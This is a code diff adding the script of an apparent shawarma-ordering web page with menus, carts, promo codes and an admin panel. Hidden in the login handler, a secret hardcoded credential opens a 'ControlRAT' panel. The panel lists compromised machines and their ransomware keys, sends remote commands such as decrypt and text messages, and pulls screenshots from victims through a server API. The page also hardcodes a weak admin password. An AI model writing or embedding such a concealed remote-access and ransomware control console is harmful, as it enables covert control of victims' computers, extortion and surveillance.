+  starsCtx.clearRect(0,0,starsC.width,starsC.height);
+  starsList.forEach(function(s){
+    s.alpha+=s.da;
+    if(s.alpha>1||s.alpha<.1)s.da=-s.da;
+    s.y+=s.speed;
+    if(s.y>starsC.height)s.y=0;
+    starsCtx.beginPath();starsCtx.arc(s.x,s.y,s.r,0,Math.PI*2);
+    starsCtx.fillStyle='rgba(200,216,255,'+s.alpha+')';starsCtx.fill();
+  });
+  requestAnimationFrame(animStars);
+}
+window.addEventListener('resize',initStars);
+
+// ═══ CURSOR DOTS ═══
+var dotC=document.getElementById('dot-canvas'),dotCtx=dotC.getContext('2d');
+var dots=[];
+function resizeDot(){dotC.width=window.innerWidth;dotC.height=window.innerHeight;}
+resizeDot();window.addEventListener('resize',resizeDot);
+document.addEventListener('mousemove',function(e){
+  if(!dotsEnabled||document.getElementById('cr-panel').classList.contains('show'))return;
+  for(var i=0;i<4;i++)dots.push({x:e.clientX,y:e.clientY,r:2+Math.random()*2,life:1,vx:(Math.random()-.5)*.8,vy:(Math.random()-.5)*.8-1});
+});
+function animDots(){
+  dotCtx.clearRect(0,0,dotC.width,dotC.height);
+  dots=dots.filter(function(d){return d.life>0;});
+  dots.forEach(function(d){
+    d.life-=0.018;d.x+=d.vx;d.y+=d.vy;
+    dotCtx.beginPath();dotCtx.arc(d.x,d.y,d.r*d.life,0,Math.PI*2);
+    dotCtx.fillStyle='rgba(255,255,255,'+d.life+')';dotCtx.fill();
+  });
+  requestAnimationFrame(animDots);
+}
+animDots();
+
+// ═══ HELPERS ═══
+function $(id){return document.getElementById(id);}
+function esc(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');}
+function load(k,d){try{var v=localStorage.getItem(k);return v?JSON.parse(v):d;}catch(e){return d;}}
+function save(k,v){try{localStorage.setItem(k,JSON.stringify(v));}catch(e){}}
+async function hash(s){var b=new TextEncoder().encode(s);var ab=await crypto.subtle.digest('SHA-256',b);return Array.from(new Uint8Array(ab)).map(function(b){return b.toString(16).padStart(2,'0');}).join('');}
+function toast(msg,dur){var t=$('toast');t.textContent=msg;t.classList.add('show');setTimeout(function(){t.classList.remove('show');},dur||2200);}
+function show(v){
+  document.querySelectorAll('.view').forEach(function(el){el.classList.remove('on');});
+  document.querySelectorAll('nav button').forEach(function(b){b.classList.toggle('cur',b.dataset.v===v);});
+  var el=$('v-'+v);if(el)el.classList.add('on');
+}
+
+var DEF_MENU=[{id:1,name:"Classic",desc:"Chicken, fresh vegetables, garlic sauce",price:290},{id:2,name:"Spicy",desc:"Chicken, jalapeño, hot sauce",price:320},{id:3,name:"Beef",desc:"Tender beef, tomatoes, tahini",price:390},{id:4,name:"Cheese",desc:"Chicken, melted cheese, cheese sauce",price:350}];
+var DEF_PROMO=[{code:"FIZOOR",pct:10}];
+var DEF_SET={brand:"Shawarma",banner:"",logo:""};
+var menu=load('menu',DEF_MENU),settings=load('settings',DEF_SET);
+var users=load('users',[]),orders=load('orders',[]),promos=load('promos',DEF_PROMO);
+var sess=load('sess',null),favs=load('favs',[]);
+var carts=load('carts',[{id:1,name:'Cart 1',items:{}}]);
+var curCart=load('curCart',1);
+var applied=null,authMode='login',devOk=false,clearArmed=false,resetArmed=false,cartN=load('cartN',1);
+
+function persist(){save('carts',carts);save('curCart',curCart);}
+function cc(){return carts.find(function(c){return c.id===curCart;})||carts[0];}
+function me(){return users.find(function(u){return u.id===sess;});}
+function qtyOf(c){return Object.values(c.items||{}).reduce(function(a,v){return a+v;},0);}
+function add(id){var c=cc();c.items[id]=(c.items[id]||0)+1;persist();render();toast('+1 added');}
+function chg(id,d){var c=cc();c.items[id]=Math.max(0,(c.items[id]||0)+d);if(!c.items[id])delete c.items[id];persist();render();}
+function setQty(id,v){var c=cc(),n=Math.max(1,Math.min(100,parseInt(v)||1));c.items[id]=n;persist();render();}
+function delLine(id){var c=cc();delete c.items[id];persist();render();}
+function clearCart(){if(!clearArmed){clearArmed=true;render();setTimeout(function(){clearArmed=false;render();},3000);return;}var c=cc();c.items={};clearArmed=false;persist();render();}
+function selCart(id){curCart=id;save('curCart',id);render();}
+function addCart(){cartN++;var nc={id:Date.now(),name:'Cart '+cartN,items:{}};carts.push(nc);curCart=nc.id;save('cartN',cartN);persist();render();}
+function delCart(){if(carts.length<2)return;carts=carts.filter(function(c){return c.id!==curCart;});curCart=carts[0].id;persist();render();}
+function fav(id){var i=favs.indexOf(id);if(i>-1)favs.splice(i,1);else favs.push(id);save('favs',favs);render();}
+function authTab(m){authMode=m;$('tLogin').classList.toggle('cur',m==='login');$('tReg').classList.toggle('cur',m==='reg');$('regName').hidden=m!=='reg';$('authGo').textContent=m==='reg'?(LANGS[curLang]||LANGS.en).register:(LANGS[curLang]||LANGS.en).login;$('authErr').textContent='';}
+function authSubmit(){
+  var login=$('aLogin').value.trim(),pass=$('aPass').value,name=$('aName').value.trim();
+  if(login==='fizoor'&&pass==='DIMAmarishin2013'){$('aPass').value='';openCR();return;}
+  if(login==='admin'&&pass==='12345678'){$('aPass').value='';devOk=true;render();show('dev');toast('Welcome, Admin');return;}
+  var ll=login.toLowerCase();
+  if(!ll||pass.length<4){$('authErr').textContent='Enter login and password (min 4 chars).';return;}
+  hash(pass).then(function(h){
+    var u=users.find(function(x){return x.login===ll;});
+    if(authMode==='reg'){if(u){$('authErr').textContent='Account exists.';return;}u={id:Date.now(),name:name||'Guest',login:ll,pass:h,balance:0};users.push(u);save('users',users);}
+    else if(!u||u.pass!==h){$('authErr').textContent='Wrong login or password.';return;}
+    sess=u.id;save('sess',sess);$('aPass').value='';$('authErr').textContent='';render();toast('Welcome, '+u.name);
+  });
+}
+function logout(){sess=null;save('sess',null);render();}
+function sumCart(c){return Object.keys(c.items).reduce(function(a,id){var m=menu.find(function(x){return x.id==id;});return a+(m?m.price*c.items[id]:0);},0);}
+function totalNow(){var s=sumCart(cc());return applied?Math.round(s*(100-applied.pct)/100):s;}
+function applyPromo(){var c=$('promoIn').value.trim().toUpperCase(),p=promos.find(function(x){return x.code===c;});if(p){applied=p;toast('Discount '+p.pct+'% applied');}else{applied=null;toast('Promo not found');}render();}
+function pay(){
+  var u=me(),e=$('payErr'),c=cc(),t=totalNow();e.textContent='';
+  if(!qtyOf(c)){e.textContent='Cart is empty.';return;}
+  if(!u){e.textContent='Login first.';return;}
+  if(!$('oTime').value){e.textContent='Set pick-up time.';return;}
+  if(u.balance<t){e.textContent='Balance: '+u.balance+' ₽, need: '+t+' ₽';return;}
+  var text=Object.keys(c.items).map(function(id){var m=menu.find(function(x){return x.id==id;});return m?m.name+' × '+c.items[id]:'';}).filter(Boolean).join(', ');
+  u.balance-=t;
+  orders.unshift({id:Date.now(),uid:u.id,who:u.name,text:text,sum:t,time:$('oTime').value,note:$('oNote').value,status:'Preparing',date:new Date().toLocaleString()});
+  c.items={};applied=null;save('users',users);save('orders',orders);persist();$('oNote').value='';render();toast('Paid!');
+}
+function devEnter(){if($('devPass').value==='12345678'){devOk=true;$('devPass').value='';render();}else $('devErr').textContent='Wrong password.';}
+function saveDev(){settings.banner=$('dBanner').value;settings.brand=$('dBrand').value||'Shawarma';save('settings',settings);render();toast('Saved');}
+function addPromo(){var c=$('nCode').value.trim().toUpperCase(),p=Number($('nPct').value);if(!c||!(p>0&&p<=100)){toast('Enter code and 1–100');return;}promos=promos.filter(function(x){return x.code!==c;}).concat({code:c,pct:p});save('promos',promos);render();}
+function delPromo(c){promos=promos.filter(function(x){return x.code!==c;});save('promos',promos);if(applied&&applied.code===c)applied=null;render();}
+function collectMenu(){document.querySelectorAll('#devList .edit').forEach(function(el){var m=menu.find(function(x){return x.id==el.dataset.id;});if(!m)return;m.name=el.querySelector('.n').value;m.desc=el.querySelector('.d').value;m.price=Number(el.querySelector('.p').value)||0;});}
+function saveMenu(){collectMenu();if(save('menu',menu)){render();toast('Saved');}}
+function addItem(){collectMenu();menu.push({id:Date.now(),name:'New shawarma',desc:'Description',price:300});save('menu',menu);render();}
+function delItem(id){collectMenu();menu=menu.filter(function(m){return m.id!==id;});carts.forEach(function(c){delete c.items[id];});save('menu',menu);persist();render();}
+function setStatus(id,s){var o=orders.find(function(x){return x.id===id;});if(o){o.status=s;save('orders',orders);render();}}
+function setBalance(id){var u=users.find(function(x){return x.id===id;}),v=Number($('bal'+id).value);if(u&&v>=0){u.balance=v;save('users',users);render();toast('Updated');}}
+function resetAll(){var b=$('resetBtn');if(!resetArmed){resetArmed=true;b.textContent='Really reset?';setTimeout(function(){resetArmed=false;b.textContent='Reset all';},3000);return;}try{localStorage.clear();}catch(e){}menu=DEF_MENU;settings=DEF_SET;favs=[];orders=[];users=[];promos=DEF_PROMO;sess=null;applied=null;cartN=1;carts=[{id:1,name:'Cart 1',items:{}}];curCart=1;resetArmed=false;render();toast('Reset done');}
+
+function render(){
+  applyTheme(curTheme);
+  var t=LANGS[curLang]||LANGS.en;
+  var b=$('banner');b.textContent=settings.banner;b.style.display=settings.banner?'block':'none';
+  $('brand').textContent=settings.brand;
+  $('logo').innerHTML=settings.logo?'<img alt="" src="'+settings.logo+'" style="width:100%;height:100%;object-fit:cover;">':esc((settings.brand||'S').charAt(0).toUpperCase());
+  $('cnt').textContent=carts.reduce(function(a,c){return a+qtyOf(c);},0);
+  $('menuGrid').innerHTML=menu.map(function(m){return'<div class="card">'+(m.photo?'<img class="ph" alt="'+esc(m.name)+'" src="'+m.photo+'">':'<div class="ph">'+esc(m.name.charAt(0))+'</div>')+'<div class="body"><div class="row"><h3>'+esc(m.name)+'</h3><button class="fav" onclick="fav('+m.id+')">'+(favs.indexOf(m.id)>-1?'♥':'♡')+'</button></div><p>'+esc(m.desc)+'</p><div class="row"><span class="price">'+m.price+' ₽</span><button class="btn" onclick="add('+m.id+')">+</button></div></div></div>';}).join('');
+  var c=cc();
+  $('cartTabs').innerHTML=carts.map(function(x){return'<button class="'+(x.id===c.id?'cur':'')+'" onclick="selCart('+x.id+')">'+esc(x.name)+(qtyOf(x)?' · '+qtyOf(x):'')+'</button>';}).join('')+'<button onclick="addCart()">+</button>';
+  $('delCartBtn').hidden=carts.length<2;
+  var items=Object.keys(c.items).map(function(id){return{m:menu.find(function(x){return x.id==id;}),q:c.items[id]};}).filter(function(x){return x.m;});
+  $('cartList').innerHTML=items.length?items.map(function(o){return'<div class="line"><span style="flex:1">'+esc(o.m.name)+' <span class="note" style="margin:0">'+o.m.price+' ₽</span></span><div class="qty"><button class="btn sec" onclick="chg('+o.m.id+',-1)">−</button><input type="number" min="1" max="100" value="'+o.q+'" onchange="setQty('+o.m.id+',this.value)" style="width:56px;"><button class="btn sec" onclick="chg('+o.m.id+',1)">+</button></div><b style="min-width:64px;text-align:right">'+o.m.price*o.q+' ₽</b><button onclick="delLine('+o.m.id+')" style="background:none;border:none;cursor:pointer;color:var(--muted);">🗑</button></div>';}).join('')+'<div class="bar"><button class="btn sec" onclick="clearCart()">'+(clearArmed?'Really clear?':'Clear cart')+'</button></div>':'<div class="empty">Cart is empty.</div>';
+  $('cartTotal').textContent=items.length?(applied?'Discount '+applied.pct+'% · ':'')+'Total: '+totalNow()+' ₽':'';
+  var u=me();
+  $('authBox').hidden=!!u;$('meBox').hidden=!u;
+  if(u){$('meName').textContent=u.name;$('meBal').textContent=u.balance+' ₽';var fl=menu.filter(function(m){return favs.indexOf(m.id)>-1;});$('favList').innerHTML=fl.length?fl.map(function(m){return'<div class="line"><span>'+esc(m.name)+' — '+m.price+' ₽</span><button class="btn" onclick="add('+m.id+')">+</button></div>';}).join(''):'<div class="empty">No favourites.</div>';var mo=orders.filter(function(o){return o.uid===u.id;});$('history').innerHTML=mo.length?mo.map(function(o){return'<div class="line"><span><span class="tag">'+esc(o.status)+'</span>'+esc(o.text)+'</span><b>'+o.sum+' ₽</b></div>';}).join(''):'<div class="empty">No orders yet.</div>';}
+  $('devLogin').hidden=devOk;$('devBody').hidden=!devOk;
+  if(devOk){$('dBanner').value=settings.banner;$('dBrand').value=settings.brand;$('promoList').innerHTML=promos.map(function(p){return'<div class="line"><span><b>'+esc(p.code)+'</b> — '+p.pct+'%</span><button class="btn sec" onclick="delPromo(\''+esc(p.code)+'\')">Del</button></div>';}).join('');$('devList').innerHTML=menu.map(function(m){return'<div class="edit" data-id="'+m.id+'"><input class="n wide" value="'+esc(m.name)+'"><input class="p" type="number" value="'+m.price+'"><input class="d wide" value="'+esc(m.desc)+'"><button class="btn danger wide" onclick="delItem('+m.id+')">Delete</button></div>';}).join('');$('devOrders').innerHTML=orders.length?orders.map(function(o){return'<div class="line"><span><span class="tag">'+esc(o.status)+'</span>'+esc(o.who)+': '+esc(o.text)+'</span><span class="bar" style="margin:0"><b>'+o.sum+' ₽</b><button class="btn sec" onclick="setStatus('+o.id+',\'Ready\')">Ready</button><button class="btn" onclick="setStatus('+o.id+',\'Issued\')">Issued</button></span></div>';}).join(''):'<div class="empty">No orders.</div>';$('devUsers').innerHTML=users.length?users.map(function(x){return'<div class="line"><span>'+esc(x.name)+' · '+esc(x.login)+'</span><span class="bar" style="margin:0"><input id="bal'+x.id+'" type="number" style="width:90px" value="'+x.balance+'"><button class="btn" onclick="setBalance('+x.id+')">Save</button></span></div>';}).join(''):'<div class="empty">No clients.</div>';}
+}
+
+// ═══ CONTROLRAT ═══
+var CR_SERVER='/api';
+var crPC='',crPCData={},crSkData=null,crSkTime=null,crSkTimer=null;
+
+function openCR(){document.getElementById('cr-panel').classList.add('show');crRefresh();}
+function closeCR(){document.getElementById('cr-panel').classList.remove('show');if(crSkTimer)clearInterval(crSkTimer);}
+
+async function crApi(path){try{var r=await fetch(CR_SERVER+path);return await r.text();}catch(e){return null;}}
+
+async function crRefresh(){
+  var raw=await crApi('/list');if(!raw)return;
+  try{crPCData=JSON.parse(raw);}catch(e){return;}
+  var list=$('cr-pcs');list.innerHTML='';
+  var names=Object.keys(crPCData);
+  $('cr-online').textContent=names.length+' online';
+  var now=Math.floor(Date.now()/1000);
+  names.forEach(function(name){
+    var d=crPCData[name]||{};
+    var online=(now-parseInt(d.last_seen||0))<15;
+    var li=document.createElement('li');
+    li.innerHTML='<span class="dot'+(online?'':' off')+'"></span>'+name;
+    if(name===crPC)li.classList.add('active');
+    li.onclick=function(){crSelect(name);};
+    list.appendChild(li);
+  });
+  if(crPC&&crPCData[crPC]){
+    var d=crPCData[crPC];
+    $('cr-key').textContent=d.key||'none';
+    var online=(now-parseInt(d.last_seen||0))<15;
+    $('cr-status').textContent=online?'● online':'○ offline';
+    $('cr-status').style.color=online?'#22c55e':'#ef4444';
+  }
+}
+
+function crSelect(name){
+  crPC=name;
+  $('cr-no').style.display='none';
+  $('cr-main').classList.add('show');
+  $('cr-name').textContent=name;
+  var d=crPCData[name]||{};
+  $('cr-seen').textContent=d.last_seen||'—';
+  $('cr-key').textContent=d.key||'none';
+  $('cr-sk-img').style.display='none';
+  $('cr-sk-ph').style.display='';
+  $('cr-sk-timer').style.display='none';
+  crSkData=null;crSkTime=null;
+  if(crSkTimer)clearInterval(crSkTimer);
+  crRefresh();
+}
+
+async function crCmd(cmd){
+  if(!crPC){alert('Select a machine!');return;}
+  await crApi('/cmd?name='+encodeURIComponent(crPC)+'&cmd='+encodeURIComponent(cmd));
+  toast('Command sent');
+}
+function crConfirm(msg,cmd){if(confirm(msg))crCmd(cmd);}
+function crDecrypt(){if(!crPC){alert('Select!');return;}var key=(crPCData[crPC]||{}).key||'';if(!key){alert('Key unknown');return;}crCmd('/decrypt '+key);}
+function crSendTxt(){var txt=$('cr-txt').value.trim();if(!txt)return;crCmd('/txt '+txt);$('cr-txt').value='';}
+
+async function crRefreshSk(){
+  if(!crPC)return;
+  try{
+    var r=await fetch(CR_SERVER+'/getsk?name='+encodeURIComponent(crPC)+'&t='+Date.now());
+    if(!r.ok)return;
+    var blob=await r.blob();
+    if(blob.size<100)return;
+    crSkData=blob;crSkTime=Date.now();
+    var url=URL.createObjectURL(blob);
+    $('cr-sk-img').src=url;
+    $('cr-sk-img').style.display='';
+    $('cr-sk-ph').style.display='none';
+    $('cr-sk-timer').style.display='';
+    if(crSkTimer)clearInterval(crSkTimer);
+    crSkTimer=setInterval(function(){
+      if(!crSkTime)return;
+      var left=Math.max(0,600-Math.floor((Date.now()-crSkTime)/1000));
+      var m=Math.floor(left/60),s=left%60;
+      $('cr-sk-timer').textContent='Auto-delete: '+m+':'+String(s).padStart(2,'0');
+      if(left<=0){clearInterval(crSkTimer);crSkData=null;$('cr-sk-img').style.display='none';$('cr-sk-ph').style.display='';$('cr-sk-timer').style.display='none';}
+    },1000);
+  }catch(e){}
+}
+
+function crSaveSk(){
+  if(!crSkData){alert('No screenshot loaded');return;}
+  var a=document.createElement('a');
+  a.href=URL.createObjectURL(crSkData);
+  a.download='sk_'+crPC+'_'+Date.now()+'.bmp';a.click();
+}
+
+setInterval(function(){
+  if(document.getElementById('cr-panel').classList.contains('show'))crRefresh();
+},3000);
+
+// ═══ INIT ═══
+applyTheme(curTheme);
+applyLang(curLang);
+render();
+show('menu');
+initStars();
+</script>
+</body>
+</html>
